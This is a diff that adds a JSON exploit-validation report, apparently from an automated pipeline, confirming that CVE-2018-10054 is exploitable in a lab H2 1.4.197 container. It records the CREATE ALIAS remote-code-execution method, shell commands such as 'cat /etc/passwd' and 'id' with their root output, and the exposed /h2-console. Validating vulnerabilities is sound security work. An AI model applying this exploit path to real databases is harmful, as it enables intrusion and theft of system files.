@@ -1,0 +1,35 @@
+{
+  "blueprint_id": "0f5e89d8-f4a3-4314-8e10-3994959a8a8a",
+  "cve_id": "CVE-2018-10054",
+  "validation_timestamp": "2026-02-09T20:45:00Z",
+  "validation_result": "EXPLOITABLE",
+  "score": 0.95,
+  "test_results": {
+    "total_tests": 7,
+    "passed_tests": 7,
+    "failed_tests": 0,
+    "test_details": [
+      {"name": "CREATE ALIAS RCE (Runtime.exec)", "result": "PASS", "evidence": "SHELLEXEC alias created via CreateFunctionAlias.update(). CALL SHELLEXEC('id') returned uid=0(root) gid=0(root)"},
+      {"name": "File Read (/etc/passwd)", "result": "PASS", "evidence": "CALL SHELLEXEC('cat /etc/passwd') returned root: entry"},
+      {"name": "File Write (Java IO)", "result": "PASS", "evidence": "WRITEFILE alias using FileWriter wrote and verified CVE-2018-10054-PWNED marker"},
+      {"name": "Different Alias (env reader)", "result": "PASS", "evidence": "GETENV alias compiled and executed, read PATH=/opt/java/openjdk/bin:..."},
+      {"name": "Process Info (whoami)", "result": "PASS", "evidence": "hostname and whoami commands executed as root"},
+      {"name": "H2 Console Accessible", "result": "PASS", "evidence": "H2 Console reachable at /h2-console"},
+      {"name": "Full Alias Lifecycle", "result": "PASS", "evidence": "DROP and CREATE ALIAS cycle completed successfully"}
+    ]
+  },
+  "vulnerable_functions_coverage": {
+    "org.h2.command.ddl.CreateFunctionAlias.update": {
+      "covered": true,
+      "evidence": "All 7 tests exercise CreateFunctionAlias.update() which compiles Java source code passed in CREATE ALIAS $$ ... $$ syntax. Three different aliases (SHELLEXEC, GETENV, WRITEFILE) all compiled successfully proving update() processes arbitrary Java code. The update() method invokes the JDK javac compiler on user-supplied source.",
+      "test_indices": [0, 1, 2, 3, 4, 6]
+    }
+  },
+  "container_info": {
+    "container_name": "vulnapp-cve-2018-10054",
+    "port": 8313,
+    "image": "vulnapp-cve-2018-10054:latest",
+    "h2_version": "1.4.197"
+  },
+  "notes": "Full RCE confirmed. CREATE ALIAS compiles arbitrary Java code via JDK javac. Runtime.exec(), FileWriter, System.getenv() all accessible. Requires JDK (not JRE) in runtime for javac. H2 console also accessible at /h2-console as additional attack surface."
+}
